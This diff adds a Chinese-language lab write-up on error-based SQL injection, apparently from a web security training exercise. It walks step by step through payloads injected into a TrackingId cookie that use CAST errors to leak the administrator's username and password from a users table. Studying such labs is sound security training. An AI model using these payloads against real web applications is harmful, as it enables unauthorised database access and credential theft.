@@ -1,0 +1,14 @@
+# 实验-利用详细的报错泄露信息
+
+同样通过burp抓包，并send to repeater，对TrackingId进行修改
+1.先用 TrackingId=ogAZZfxtOKUELbuJ' AND CAST((SELECT username from users) AS int)--
+  发现回显报错中，我们的输入被截断，说明超长，因此可以把ID删掉
+2.用 TrackingId=' AND CAST((SELECT username from users) AS int)--
+  报错中，提示 argument of AND must be type boolean, not type integer，即and语句必须为bool值，因此加上and 1=cast（...）
+3.用 TrackingId=' AND 1=CAST((SELECT username from users) AS int)--
+  报错中，提示“ more than one row returned by a subquery used as an expression”
+  因此发现子查询返回多行，加上限制limit 1
+4. 用 TrackingId=' AND 1=CAST((SELECT username from users limit 1) AS int)--
+  报错中，显示 invalid input syntax for type integer: "administrator"，看来administrator就是users表中的第一个user
+5. 用 TrackingId=' AND 1=CAST((SELECT password from users limit 1) AS int)--
+  报错中，显示 invalid input syntax for type integer: "6qt3r80i6k5tc11191uc"，这就是第一行的密码，也就是administrator的密码
